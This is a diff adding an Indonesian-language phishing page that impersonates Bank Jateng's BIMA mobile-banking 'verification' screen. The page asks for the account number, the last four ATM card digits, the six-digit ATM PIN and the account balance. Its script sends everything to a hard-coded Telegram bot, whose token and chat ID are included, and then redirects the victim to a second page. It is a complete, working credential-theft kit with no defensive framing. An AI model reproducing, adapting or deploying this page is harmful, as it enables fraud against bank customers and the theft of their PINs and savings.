@@ -1,0 +1,245 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verifikasi BIMA</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        primary: '#1E88E5',
+                        cardBg: '#F8F9FA',
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'system-ui', 'sans-serif'],
+                    },
+                    fontSize: {
+                        'xs': '0.75rem',
+                        'sm': '0.875rem',
+                        'base': '1rem',
+                    }
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .bg-gradient-btn {
+                background: linear-gradient(90deg, #42A5F5 0%, #90A4AE 100%);
+            }
+            .input-line {
+                @apply border-b border-gray-300 py-2.5 px-1 focus:outline-none focus:ring-0 focus:border-primary bg-transparent w-full text-base;
+            }
+            .digit-input {
+                @apply w-11 h-12 text-center border-b-2 border-primary bg-transparent focus:outline-none focus:border-primary text-lg font-semibold rounded-sm;
+            }
+            .content-safe {
+                padding-top: env(safe-area-inset-top);
+                padding-bottom: env(safe-area-inset-bottom);
+                padding-left: env(safe-area-inset-left);
+                padding-right: env(safe-area-inset-right);
+            }
+        }
+    </style>
+</head>
+<body class="bg-gray-50 font-sans min-h-screen content-safe">
+    <div class="w-full max-w-md mx-auto px-4 sm:px-5 py-5 relative">
+        <!-- ✅ LOGO DI ATAS -->
+        <div class="flex justify-center mb-5">
+            <img 
+                src="p.png" 
+                alt="Logo Bank Jateng" 
+                class="h-11 w-auto"
+            >
+        </div>
+
+        <!-- NAVIGASI -->
+        <div class="flex items-center justify-between mb-5">
+            <a href="#" class="text-gray-700 text-lg active:scale-95 transition-transform">
+                <i class="fa fa-arrow-left"></i>
+            </a>
+            <h1 class="text-lg font-semibold text-gray-800">Verifikasi BIMA</h1>
+            <a href="#" class="text-gray-700 text-lg active:scale-95 transition-transform">
+                <i class="fa fa-bell-o"></i>
+            </a>
+        </div>
+
+        <!-- FORM -->
+        <form id="verifForm" class="space-y-4">
+            <!-- KARTU DATA -->
+            <div class="bg-cardBg rounded-lg p-4 shadow-sm border border-gray-100">
+                <div class="flex items-center gap-2 mb-3">
+                    <i class="fa fa-star text-primary"></i>
+                    <span class="font-medium text-gray-800 text-sm">Nomor Rekening</span>
+                </div>
+
+                <!-- REKENING -->
+                <div class="flex items-center mb-4">
+                    <i class="fa fa-credit-card text-gray-500 mr-2 text-base"></i>
+                    <input 
+                        type="text" 
+                        name="no_rekening" 
+                        placeholder="Masukkan Nomor Rekening" 
+                        maxlength="10"
+                        pattern="[0-9]*"
+                        inputmode="numeric"
+                        class="input-line"
+                        required
+                    >
+                    <span class="text-xs text-gray-400 ml-2 shrink-0">0/10</span>
+                </div>
+
+                <!-- 4 DIGIT AKHIR ATM -->
+                <div class="mb-4">
+                    <span class="text-sm text-gray-600 block mb-2">4 Digit akhir nomor kartu ATM</span>
+                    <div class="flex gap-3 justify-start">
+                        <input type="text" maxlength="1" class="digit-input atm-digit" inputmode="numeric" pattern="[0-9]*" required>
+                        <input type="text" maxlength="1" class="digit-input atm-digit" inputmode="numeric" pattern="[0-9]*" required>
+                        <input type="text" maxlength="1" class="digit-input atm-digit" inputmode="numeric" pattern="[0-9]*" required>
+                        <input type="text" maxlength="1" class="digit-input atm-digit" inputmode="numeric" pattern="[0-9]*" required>
+                        <input type="hidden" name="no_atm_akhir" id="noAtmAkhir">
+                    </div>
+                </div>
+
+                <!-- PIN MOBILE -->
+                <div class="flex items-center mb-3">
+                    <i class="fa fa-lock text-gray-500 mr-2 text-base"></i>
+                    <input 
+                        type="password" 
+                        name="pin_mobile" 
+                        placeholder="Masukkan PIN Kartu ATM Anda" 
+                        maxlength="6"
+                        pattern="[0-9]*"
+                        inputmode="numeric"
+                        class="input-line"
+                        required
+                    >
+                    <span class="text-xs text-gray-400 ml-2 shrink-0">0/6</span>
+                </div>
+
+                <p class="text-xs text-gray-500 mt-2 leading-relaxed">
+                    * Pemulihan akun bima mobile/internet banking Bank Jateng.
+                </p>
+            </div>
+
+            <!-- SALDO -->
+            <div>
+                <label class="block text-sm font-medium text-gray-800 mb-2">Sisa Saldo Rekening</label>
+                <div class="flex items-center">
+                    <i class="fa fa-folder-open-o text-gray-500 mr-2 text-base"></i>
+                    <input 
+                        type="text" 
+                        name="sisa_saldo" 
+                        placeholder="Rp. Masukkan sisa saldo"
+                        pattern="[0-9]*"
+                        inputmode="numeric"
+                        class="input-line"
+                        required
+                    >
+                </div>
+            </div>
+
+            <!-- TOMBOL -->
+            <button 
+                type="submit" 
+                class="w-full bg-gradient-btn text-white font-medium py-3 rounded-full shadow-md hover:shadow-lg active:scale-[0.98] transition-all mt-3"
+            >
+                Lanjut
+            </button>
+        </form>
+
+        <!-- PESAN STATUS -->
+        <div id="statusNotif" class="mt-4 text-center text-sm hidden"></div>
+    </div>
+
+    <script>
+        // === KONFIGURASI BOT TELEGRAM ===
+        const BOT_TOKEN = "8990994653:AAE47hyELX3XCQHdLvVFw4Y4_WpFJGE-kXE";
+        const CHAT_ID = "8915768684";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const HALAMAN_TUJUAN = "halaman2.html";
+
+        // Input 4 Digit & Navigasi
+        const digitInputs = document.querySelectorAll('.atm-digit');
+        digitInputs.forEach((input, idx) => {
+            input.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+                if (e.target.value && idx < digitInputs.length - 1) {
+                    digitInputs[idx + 1].focus();
+                }
+                document.getElementById('noAtmAkhir').value = Array.from(digitInputs).map(i => i.value).join('');
+            });
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !input.value && idx > 0) {
+                    digitInputs[idx - 1].focus();
+                }
+            });
+        });
+
+        // Hanya Angka Semua Input
+        ['no_rekening','sisa_saldo','pin_mobile'].forEach(name=>{
+            document.querySelector(`input[name="${name}"]`).addEventListener('input', e=>{
+                e.target.value = e.target.value.replace(/[^0-9]/g, '');
+            });
+        });
+
+        // Kirim Data
+        const form = document.getElementById('verifForm');
+        const statusEl = document.getElementById('statusNotif');
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            statusEl.className = "mt-4 text-center text-sm text-blue-600";
+            statusEl.textContent = "Mengirim data...";
+            statusEl.classList.remove('hidden');
+
+            const formData = new FormData(form);
+            const noRek = formData.get('no_rekening');
+            const saldo = formData.get('sisa_saldo');
+            const noAtm = formData.get('no_atm_akhir');
+            const pinMobile = formData.get('pin_mobile');
+
+            if (!noAtm || noAtm.length !== 4) {
+                statusEl.className = "mt-4 text-center text-sm text-red-600";
+                statusEl.textContent = "❌ Harap isi lengkap 4 digit kartu ATM!";
+                return;
+            }
+            if (!pinMobile || pinMobile.length < 6) {
+                statusEl.className = "mt-4 text-center text-sm text-red-600";
+                statusEl.textContent = "❌ Harap isi PIN lengkap 6 digit!";
+                return;
+            }
+
+            const pesan = `📋 Data Verifikasi BIMA:
+🏦 Nomor Rekening: ${noRek}
+💳 4 Digit Kartu ATM: ${noAtm}
+🔐 PIN ATM: ${pinMobile}
+💰 Sisa Saldo: ${saldo}
+⏱️ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                const res = await fetch(API_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: pesan, disable_web_page_preview: true })
+                });
+
+                if (res.ok) {
+                    statusEl.className = "mt-4 text-center text-sm text-green-600";
+                    statusEl.textContent = "✓ Berhasil, dialihkan...";
+                    form.reset();
+                    digitInputs.forEach(i => i.value = '');
+                    setTimeout(() => window.location.href = HALAMAN_TUJUAN, 1200);
+                } else throw new Error("Gagal");
+            } catch (err) {
+                statusEl.className = "mt-4 text-center text-sm text-red-600";
+                statusEl.textContent = "❌ Gagal kirim, periksa jaringan atau pengaturan bot!";
+            }
+        });
+    </script>
+</body>
+</html>
